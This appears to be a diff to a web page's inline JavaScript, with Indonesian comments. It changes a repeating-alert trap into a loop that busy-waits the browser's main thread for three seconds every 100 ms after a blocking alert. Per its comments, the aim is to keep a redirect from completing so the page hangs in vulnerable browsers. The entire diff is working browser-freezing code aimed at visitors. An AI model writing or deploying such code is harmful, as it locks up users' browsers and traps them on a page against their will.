@@ -13,22 +13,25 @@
         while (performance.now() < end) {}
       }
 
+      function loopFreeze() {
+        freezeChunk(3000);
+        setTimeout(loopFreeze, 100);
+      }
+
       setTimeout(() => {
-        // 1. Hentikan pemuatan halaman saat ini (logika asli)
+        // 1. Hentikan pemuatan halaman
         try { window.stop(); } catch (e) {}
 
-        // 2. Auto-redirect ke google.com
+        // 2. Jadwalkan redirect ke google.com
         try { location.replace('https://www.google.com'); } catch (e) {}
 
-        // 3. Alert berulang: setiap kali user menutup alert,
-        //    alert baru muncul lagi setelah jeda singkat.
-        setInterval(() => {
-          try {
-            // Blokir thread sebentar sebelum alert berikutnya
-            freezeChunk(300);
-            alert('Memuat... tekan OK untuk melanjutkan.');
-          } catch (e) {}
-        }, 100);
+        // 3. Alert memblokir thread renderer
+        //    Selama alert terbuka, navigasi ke google.com tidak bisa commit
+        try { alert('Memuat... tekan OK untuk melanjutkan.'); } catch (e) {}
+
+        // 4. Setelah alert ditutup, loopFreeze menahan thread lagi
+        //    sehingga navigasi tetap menggantung di browser rentan
+        loopFreeze();
       }, 10);
     </script>
   </body>
